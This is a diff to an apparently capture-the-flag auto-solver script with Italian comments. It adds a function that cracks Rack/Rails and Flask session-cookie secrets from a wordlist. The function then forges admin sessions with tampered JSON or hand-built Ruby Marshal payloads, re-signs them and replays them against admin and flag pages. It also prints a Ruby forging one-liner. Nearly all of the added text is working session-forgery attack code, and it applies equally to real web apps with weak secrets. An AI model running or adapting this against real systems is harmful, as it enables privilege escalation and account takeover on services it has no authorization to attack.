@@ -1182,6 +1182,103 @@ def attack_jwt(start, got):
 _JWT_SECRETS = ("secret", "password", "key", "admin", "changeme", "jwt", "123456",
                 "s3cr3t", "supersecret", "token", "flag", "secretkey", "private")
 
+# segreti trovati nel sorgente allegato (./solver source): usati live per forgiare
+_SRC_SECRETS = set()
+
+def _sign_wordlist(host=""):
+    """Candidati per crackare la firma di una sessione: comuni + host + quelli
+    pescati dal sorgente allegato. Generale, nessun nome di challenge."""
+    base = _nome_host = (host or "").split(":")[0]
+    extra = [base, base.split(".")[0] if base else "", "s3cret", "CHANGE_ME",
+             "development", "rails", "rack", "sessionsecret", "mysecret"]
+    seen, out = set(), []
+    for s in list(_SRC_SECRETS) + list(_JWT_SECRETS) + extra:
+        if s and s not in seen:
+            seen.add(s)
+            out.append(s)
+    return out
+
+# Marshal Ruby minimale (v4.8) per riforgiare una sessione Rack senza Ruby:
+_MARSHAL_ADMIN = (b"\x04\x08{\x06I\"\nadmin\x06:\x06ETT",              # {"admin"=>true}
+                  b"\x04\x08{\x06I\"\tuser\x06:\x06ETI\"\nadmin\x06:\x06ET")  # {"user"=>"admin"}
+
+def _flask_sig(secret, signed):
+    """Firma di una sessione Flask (itsdangerous: key=HMAC(secret,'cookie-session'),
+    poi HMAC-SHA1 sul 'payload.timestamp')."""
+    key = hmac.new(secret.encode(), b"cookie-session", hashlib.sha1).digest()
+    mac = hmac.new(key, signed.encode(), hashlib.sha1).digest()
+    return base64.urlsafe_b64encode(mac).rstrip(b"=").decode()
+
+def _replay_cookie(start, c, newval, note, got):
+    """Rimette il cookie forgiato nel jar e ricontrolla le pagine tipiche."""
+    grab = _grab(got)
+    orig = c.value
+    c.value = newval
+    for path in ("", "admin", "home", "profile", "account", "dashboard", "flag"):
+        u = urllib.parse.urljoin(start, path)
+        _, hh, bb, _ = http(u, note=f"{note} -> {path or '/'}")
+        _scan_resp(grab, bb, hh, note)
+        if got:
+            return True
+    c.value = orig
+    return False
+
+def attack_signed_cookie(start, got):
+    """Sessione FIRMATA (Rack 'data--hmac', Flask 'payload.ts.sig', Rails): cracca il
+    secret da wordlist, poi riforgia la sessione con privilegi elevati e la rimanda.
+    Stampa SEMPRE il secret trovato (serve anche se il forge non combacia)."""
+    host = urllib.parse.urlsplit(start).hostname or ""
+    wl = _sign_wordlist(host)
+    for c in list(_cj):
+        raw = urllib.parse.unquote(c.value or "")
+        # --- Rack / Rails:  data--hexhmac ---
+        if "--" in raw and re.search(r'--[0-9a-f]{40}$|--[0-9a-f]{64}$', raw):
+            data, sig = raw.rsplit("--", 1)
+            dm = hashlib.sha256 if len(sig) == 64 else hashlib.sha1
+            sec = next((s for s in wl
+                        if hmac.new(s.encode(), data.encode(), dm).hexdigest() == sig), None)
+            if not sec:
+                print(f"      [AUTO] sessione firmata '{c.name}' (Rack/Rails) ma secret non in lista")
+                continue
+            print(f"      [AUTO] SECRET trovato per '{c.name}': '{sec}' (HMAC-{dm().name})")
+            # payload JSON -> manometti; altrimenti Marshal -> prova {admin:true}/{user:admin}
+            cands = []
+            try:
+                obj = json.loads(b64d(data))
+                nd = base64.b64encode(json.dumps(_tamper_json(obj),
+                     separators=(",", ":")).encode()).decode()
+                cands.append(nd)
+            except Exception:
+                cands += [base64.b64encode(m).decode() for m in _MARSHAL_ADMIN]
+            for nd in cands:
+                ns = hmac.new(sec.encode(), nd.encode(), dm).hexdigest()
+                fv = urllib.parse.quote(nd + "--" + ns, safe="")
+                if _replay_cookie(start, c, fv, f"rack-forge {c.name}", got):
+                    return got
+            print(f"      [AUTO] secret ok ma payload Marshal non editabile in stdlib. Forgia con:")
+            print(f"             ruby -rbase64 -e 'd=Base64.strict_encode64(Marshal.dump("
+                  f"{{\"admin\"=>true}})); require \"openssl\"; "
+                  f"puts d+\"--\"+OpenSSL::HMAC.hexdigest(\"{dm().name.upper()}\",\"{sec}\",d)'")
+            continue
+        # --- Flask:  payload.timestamp.sig  (non JWT) ---
+        parts = (c.value or "").split(".")
+        if len(parts) == 3 and not (c.value or "").startswith("eyJ") and not raw.startswith("."):
+            signed = parts[0] + "." + parts[1]
+            sec = next((s for s in wl if _flask_sig(s, signed) == parts[2]), None)
+            if not sec:
+                continue
+            print(f"      [AUTO] SECRET Flask trovato per '{c.name}': '{sec}'")
+            try:
+                obj = json.loads(b64d(parts[0]))
+            except Exception:
+                continue
+            np = _b64url(json.dumps(_tamper_json(obj), separators=(",", ":")).encode())
+            nsigned = np + "." + parts[1]
+            fv = nsigned + "." + _flask_sig(sec, nsigned)
+            if _replay_cookie(start, c, fv, f"flask-forge {c.name}", got):
+                return got
+    return got
+
 
 def attack_pin(start, inv, got):
     """PIN/codice corto verificato con l'operatore 'in' (sottostringa): invia TUTTI
@@ -1821,6 +1918,8 @@ def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
+                      lambda: attack_signed_cookie(start, got)),
                      ("cookie numerico/timestamp -> 0 (sblocco)",
                       lambda: attack_time_cookie(start, got)),
                      ("cookie base64/JSON (is_admin, prezzi)",
@@ -2275,6 +2374,7 @@ def t_cookie(url=None):
     url = url if url is not None else ask("URL: ")
     s, h, b, _ = http(url)
     print("Set-Cookie:", h.get("Set-Cookie", "(nessuno)"))
+    got = set()
     for c in _cj:
         print(f"- {c.name} = {c.value}")
         if re.match(r'^[\w-]+\.[\w-]+\.', c.value):
@@ -2284,6 +2384,13 @@ def t_cookie(url=None):
                 print("    base64 ->", b64d(c.value).decode("utf-8", "replace"))
             except Exception:
                 pass
+    # sessione firmata (Rack/Flask/Rails): cracca secret + forgia + replay
+    attack_signed_cookie(url, got)
+    attack_jwt(url, got)
+    for f in got:
+        print(f"\n  [+++] FLAG: {f}")
+    if got:
+        return
     if ask("Forgiare un cookie e rifare la richiesta? [s/N]: ").lower() == "s":
         name = ask("nome: ")
         val = ask("valore (es. true / admin / base64): ")
@@ -2663,7 +2770,8 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             "py": ["import urllib.request as U",
                    f"r=U.urlopen(U.Request('{base}', headers={{'Cookie':'{n}=admin'}}))",
                    "print(r.read().decode())   # prova anche =0 (timestamp) o base64(JSON) is_admin=1"],
-            "run": lambda got: (attack_elevate(start, inv, got),
+            "run": lambda got: (attack_signed_cookie(start, got),
+                                attack_elevate(start, inv, got),
                                 attack_time_cookie(start, got),
                                 attack_json_cookie(start, got)),
             "chrome": ["Application -> Cookies: seleziona il sito",
@@ -4041,6 +4149,10 @@ def _scan_source(files):
                     extra = ("   <- concatena input: probabile SQLi"
                              if label.startswith("SQL") and _SQL_CONCAT.search(s) else "")
                     res.setdefault(label, []).append((prio, name, i, s + extra))
+    for _, _, _, line in res.get("SECRET / chiave", []):      # alimenta i forge live
+        m = re.search(r'''[:=]\s*[\'"]([^\'"\n]{3,})[\'"]''', line)
+        if m:
+            _SRC_SECRETS.add(m.group(1))
     return res
 
 def _print_source(res, files):
